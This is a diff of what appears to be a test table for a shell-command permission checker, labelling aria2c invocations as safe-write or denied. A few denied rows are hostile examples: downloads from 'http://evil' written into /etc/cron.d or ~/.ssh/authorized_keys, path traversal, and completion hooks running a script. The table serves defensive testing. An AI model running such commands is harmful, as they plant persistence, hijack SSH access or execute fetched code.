@@ -3818,278 +3818,160 @@ argocd version -h	inert
 argocd version x	inert
 argocd x	denied
 aria2c	denied
-aria2c --all-proxy	safe-write
-aria2c --all-proxy --all-proxy x	safe-write
-aria2c --all-proxy --allow-overwrite	safe-write
 aria2c --all-proxy x	safe-write
 aria2c --all-proxy-passwd x	safe-write
 aria2c --all-proxy-user x	safe-write
 aria2c --allow-overwrite	safe-write
+aria2c --allow-overwrite --all-proxy x	safe-write
+aria2c --allow-overwrite --allow-piece-length-change	safe-write
+aria2c --allow-overwrite x	denied
 aria2c --allow-piece-length-change	safe-write
 aria2c --always-resume	safe-write
 aria2c --async-dns	safe-write
 aria2c --auto-file-renaming	safe-write
-aria2c --auto-save-interval	safe-write
-aria2c --bt-detach-seed-only	safe-write
-aria2c --bt-enable-hook-after-hash-check	safe-write
-aria2c --bt-enable-lpd	safe-write
-aria2c --bt-exclude-tracker	safe-write
-aria2c --bt-force-encryption	safe-write
-aria2c --bt-hash-check-seed	safe-write
-aria2c --bt-load-saved-metadata	safe-write
-aria2c --bt-meta-data	safe-write
-aria2c --bt-metadata-only	safe-write
-aria2c --bt-min-crypto-level	safe-write
-aria2c --bt-prioritize-piece	safe-write
-aria2c --bt-remove-unselected-file	safe-write
-aria2c --bt-request-peer-speed-limit	safe-write
-aria2c --bt-require-crypto	safe-write
-aria2c --bt-save-metadata	safe-write
-aria2c --bt-seed-unverified	safe-write
-aria2c --bt-stop-timeout	safe-write
-aria2c --bt-tracker	safe-write
-aria2c --bt-tracker x	safe-write
-aria2c --bt-tracker-connect-timeout	safe-write
-aria2c --bt-tracker-interval	safe-write
-aria2c --bt-tracker-timeout	safe-write
-aria2c --ca-certificate	safe-write
+aria2c --auto-save-interval x	safe-write
 aria2c --ca-certificate x	safe-write
-aria2c --certificate	safe-write
 aria2c --certificate x	safe-write
 aria2c --check-certificate	safe-write
 aria2c --check-integrity	safe-write
-aria2c --checksum	safe-write
 aria2c --checksum x	safe-write
 aria2c --conditional-get	safe-write
-aria2c --conf-path	denied
-aria2c --conf-path x	denied
-aria2c --connect-timeout	safe-write
 aria2c --connect-timeout x	safe-write
-aria2c --console-log-level	safe-write
 aria2c --console-log-level x	safe-write
 aria2c --content-disposition-default-utf8	safe-write
 aria2c --continue	safe-write
-aria2c --continue x	safe-write
-aria2c --daemon	safe-write
-aria2c --deferred-input	safe-write
-aria2c --dht-entry-point	safe-write
-aria2c --dht-entry-point x	safe-write
-aria2c --dht-entry-point6	safe-write
-aria2c --dht-file-path	safe-write
-aria2c --dht-file-path x	safe-write
-aria2c --dht-file-path6	safe-write
-aria2c --dht-listen-addr6	safe-write
-aria2c --dht-listen-port	safe-write
-aria2c --dht-message-timeout	safe-write
-aria2c --dir	safe-write
 aria2c --dir x	safe-write
 aria2c --disable-ipv6	safe-write
-aria2c --disk-cache	safe-write
 aria2c --disk-cache x	safe-write
-aria2c --dns-timeout	safe-write
-aria2c --dns-timeout x	safe-write
-aria2c --download-result	safe-write
-aria2c --dscp	safe-write
-aria2c --enable-async-dns	safe-write
+aria2c --download-result x	safe-write
+aria2c --dry-run	safe-write
+aria2c --dscp x	safe-write
 aria2c --enable-color	safe-write
-aria2c --enable-dht	safe-write
-aria2c --enable-dht6	safe-write
 aria2c --enable-http-keep-alive	safe-write
 aria2c --enable-http-pipelining	safe-write
 aria2c --enable-mmap	safe-write
-aria2c --enable-peer-exchange	safe-write
-aria2c --enable-rpc	safe-write
-aria2c --event-poll	safe-write
-aria2c --exclude-domains	safe-write
-aria2c --exclude-paths	safe-write
-aria2c --exclude-paths x	safe-write
-aria2c --ftp-passwd	safe-write
+aria2c --event-poll x	safe-write
+aria2c --file-allocation x	safe-write
+aria2c --force-save	safe-write
+aria2c --force-sequential	safe-write
 aria2c --ftp-passwd x	safe-write
 aria2c --ftp-pasv	safe-write
-aria2c --ftp-proxy	safe-write
 aria2c --ftp-proxy x	safe-write
-aria2c --ftp-user	safe-write
+aria2c --ftp-proxy-passwd x	safe-write
+aria2c --ftp-proxy-user x	safe-write
+aria2c --ftp-reuse-connection	safe-write
 aria2c --ftp-user x	safe-write
-aria2c --header	safe-write
 aria2c --header x	safe-write
 aria2c --help	safe-write
 aria2c --http-accept-gzip	safe-write
 aria2c --http-auth-challenge	safe-write
 aria2c --http-no-cache	safe-write
-aria2c --http-passwd	safe-write
 aria2c --http-passwd x	safe-write
-aria2c --http-proxy	safe-write
 aria2c --http-proxy x	safe-write
-aria2c --http-user	safe-write
+aria2c --http-proxy-passwd x	safe-write
+aria2c --http-proxy-user x	safe-write
 aria2c --http-user x	safe-write
-aria2c --https-proxy	safe-write
 aria2c --https-proxy x	safe-write
+aria2c --https-proxy-passwd x	safe-write
+aria2c --https-proxy-user x	safe-write
 aria2c --human-readable	safe-write
-aria2c --index-out	safe-write
-aria2c --index-out x	safe-write
-aria2c --input-file	denied
-aria2c --input-file x	denied
 aria2c --keep-unfinished-download-result	safe-write
-aria2c --listen-port	safe-write
-aria2c --listen-port x	safe-write
-aria2c --load-cookies	safe-write
 aria2c --load-cookies x	safe-write
-aria2c --log	safe-write
 aria2c --log x	safe-write
-aria2c --log-level	safe-write
 aria2c --log-level x	safe-write
-aria2c --lowest-speed-limit	safe-write
 aria2c --lowest-speed-limit x	safe-write
-aria2c --max-concurrent-downloads	safe-write
 aria2c --max-concurrent-downloads x	safe-write
-aria2c --max-connection-per-server	safe-write
 aria2c --max-connection-per-server x	safe-write
-aria2c --max-download-limit	safe-write
 aria2c --max-download-limit x	safe-write
-aria2c --max-download-result	safe-write
-aria2c --max-file-not-found	safe-write
-aria2c --max-mmap-limit	safe-write
-aria2c --max-overall-download-limit	safe-write
+aria2c --max-download-result x	safe-write
+aria2c --max-file-not-found x	safe-write
+aria2c --max-mmap-limit x	safe-write
 aria2c --max-overall-download-limit x	safe-write
-aria2c --max-overall-upload-limit	safe-write
-aria2c --max-overall-upload-limit x	safe-write
-aria2c --max-resume-failure-tries	safe-write
-aria2c --max-tries	safe-write
+aria2c --max-resume-failure-tries x	safe-write
 aria2c --max-tries x	safe-write
-aria2c --max-upload-limit	safe-write
-aria2c --max-upload-limit x	safe-write
-aria2c --metalink-base-uri	safe-write
-aria2c --metalink-enable-unique-protocol	safe-write
-aria2c --metalink-file	denied
-aria2c --metalink-file x	denied
-aria2c --metalink-language	safe-write
-aria2c --metalink-location	safe-write
-aria2c --metalink-os	safe-write
-aria2c --metalink-preferred-protocol	safe-write
-aria2c --metalink-server	safe-write
-aria2c --metalink-version	safe-write
-aria2c --min-split-size	safe-write
 aria2c --min-split-size x	safe-write
-aria2c --min-tls-version	safe-write
-aria2c --multiple-interface	safe-write
-aria2c --netrc-path	safe-write
+aria2c --min-tls-version x	safe-write
+aria2c --multiple-interface x	safe-write
+aria2c --netrc-path x	safe-write
 aria2c --no-conf	safe-write
-aria2c --no-file-allocation-limit	safe-write
+aria2c --no-file-allocation-limit x	safe-write
 aria2c --no-netrc	safe-write
 aria2c --no-want-digest-header	safe-write
-aria2c --on-bt-download-complete	safe-write
-aria2c --on-download-complete	safe-write
-aria2c --on-download-error	safe-write
-aria2c --on-download-pause	safe-write
-aria2c --on-download-start	safe-write
-aria2c --on-download-stop	safe-write
-aria2c --out	safe-write
 aria2c --out x	safe-write
-aria2c --parameterized-uri	denied
-aria2c --parameterized-uri x	denied
 aria2c --pause	safe-write
-aria2c --pause-metadata	safe-write
-aria2c --peer-agent	safe-write
-aria2c --peer-id-prefix	safe-write
-aria2c --piece-length	safe-write
-aria2c --private-key	safe-write
-aria2c --proxy-method	safe-write
+aria2c --piece-length x	safe-write
+aria2c --private-key x	safe-write
 aria2c --proxy-method x	safe-write
 aria2c --quiet	safe-write
 aria2c --realtime-chunk-checksum	safe-write
-aria2c --referer	safe-write
 aria2c --referer x	safe-write
 aria2c --remote-time	safe-write
 aria2c --remove-control-file	safe-write
-aria2c --retry-wait	safe-write
 aria2c --retry-wait x	safe-write
 aria2c --reuse-uri	safe-write
-aria2c --rpc-allow-origin-all	safe-write
-aria2c --rpc-listen-all	safe-write
-aria2c --rpc-listen-port	safe-write
-aria2c --rpc-listen-port x	safe-write
-aria2c --rpc-max-request-size	safe-write
-aria2c --rpc-passwd	safe-write
-aria2c --rpc-passwd x	safe-write
-aria2c --rpc-save-upload-metadata	safe-write
-aria2c --rpc-secret	safe-write
-aria2c --rpc-secret x	safe-write
-aria2c --rpc-secure	safe-write
-aria2c --rpc-user	safe-write
-aria2c --rpc-user x	safe-write
-aria2c --save-cookies	safe-write
 aria2c --save-cookies x	safe-write
 aria2c --save-not-found	safe-write
-aria2c --save-session	safe-write
 aria2c --save-session x	safe-write
-aria2c --save-session-interval	safe-write
-aria2c --seed-ratio	safe-write
-aria2c --seed-ratio x	safe-write
-aria2c --seed-time	safe-write
-aria2c --seed-time x	safe-write
-aria2c --select-file	safe-write
-aria2c --select-file x	safe-write
-aria2c --server-stat-of	safe-write
+aria2c --save-session-interval x	safe-write
 aria2c --server-stat-of x	safe-write
-aria2c --server-stat-timeout	safe-write
+aria2c --server-stat-timeout x	safe-write
 aria2c --show-console-readout	safe-write
-aria2c --show-files	safe-write
-aria2c --socket-recv-buffer-size	safe-write
-aria2c --split	safe-write
+aria2c --socket-recv-buffer-size x	safe-write
 aria2c --split x	safe-write
-aria2c --ssh-host-key-md	safe-write
+aria2c --ssh-host-key-md x	safe-write
 aria2c --stderr	safe-write
-aria2c --stderr x	safe-write
-aria2c --stop	safe-write
-aria2c --stop-with-process	safe-write
-aria2c --stream-piece-selector	safe-write
-aria2c --summary-interval	safe-write
+aria2c --stop x	safe-write
+aria2c --stop-with-process x	safe-write
+aria2c --stream-piece-selector x	safe-write
 aria2c --summary-interval x	safe-write
-aria2c --timeout	safe-write
 aria2c --timeout x	safe-write
-aria2c --torrent-file	denied
-aria2c --torrent-file x	denied
 aria2c --truncate-console-readout	safe-write
-aria2c --uri-selector	safe-write
 aria2c --uri-selector x	safe-write
 aria2c --use-head	safe-write
-aria2c --user-agent	safe-write
 aria2c --user-agent x	safe-write
 aria2c --version	safe-write
-aria2c -D	safe-write
-aria2c -T x	denied
+aria2c -M file.metalink	denied
+aria2c -R	safe-write
 aria2c -U x	safe-write
 aria2c -V	safe-write
 aria2c -Z	safe-write
+aria2c -Z -o out https://example.com/.envrc	denied
 aria2c -c	safe-write
-aria2c -c x	safe-write
-aria2c -d	safe-write
+aria2c -d downloads --on-bt-download-complete ./x.sh https://example.com/a.iso	denied
+aria2c -d downloads --on-bt-download-complete=./x.sh https://example.com/a.iso	denied
+aria2c -d downloads --on-download-complete ./x.sh https://example.com/a.iso	denied
+aria2c -d downloads --on-download-complete=./x.sh https://example.com/a.iso	denied
+aria2c -d downloads --on-download-error ./x.sh https://example.com/a.iso	denied
+aria2c -d downloads --on-download-error=./x.sh https://example.com/a.iso	denied
+aria2c -d downloads --on-download-pause ./x.sh https://example.com/a.iso	denied
+aria2c -d downloads --on-download-pause=./x.sh https://example.com/a.iso	denied
+aria2c -d downloads --on-download-start ./x.sh https://example.com/a.iso	denied
+aria2c -d downloads --on-download-start=./x.sh https://example.com/a.iso	denied
+aria2c -d downloads --on-download-stop ./x.sh https://example.com/a.iso	denied
+aria2c -d downloads --on-download-stop=./x.sh https://example.com/a.iso	denied
+aria2c -d downloads -x 4 -s 4 https://example.com/a.tar.gz	safe-write
 aria2c -d downloads http://x.com/a/../b	safe-write
+aria2c -d downloads https://example.com/a.tar.gz	safe-write
 aria2c -d x	safe-write
 aria2c -d/etc/cron.d -o job http://evil/payload	denied
 aria2c -h	safe-write
-aria2c -i	denied
-aria2c -i x	denied
-aria2c -j	safe-write
+aria2c -i urls.txt	denied
 aria2c -j x	safe-write
-aria2c -l	safe-write
+aria2c -k x	safe-write
 aria2c -l x	safe-write
-aria2c -m	safe-write
+aria2c -l ~/.zshrc -d downloads https://example.com/a.tar.gz	denied
 aria2c -m x	safe-write
 aria2c -n	safe-write
-aria2c -n x	safe-write
-aria2c -o	safe-write
+aria2c -o out.tar.gz https://example.com/a.tar.gz	safe-write
 aria2c -o x	safe-write
 aria2c -o$HOME/.ssh/authorized_keys http://evil	denied
 aria2c -o../../../../etc/cron.d/job http://evil	denied
 aria2c -oout.zip http://x/f	safe-write
+aria2c -p	safe-write
 aria2c -q	safe-write
-aria2c -s	safe-write
 aria2c -s x	safe-write
-aria2c -t	safe-write
 aria2c -t x	safe-write
 aria2c -v	safe-write
-aria2c -x	safe-write
 aria2c -x x	safe-write
 aria2c x	denied
 arp	safe-read
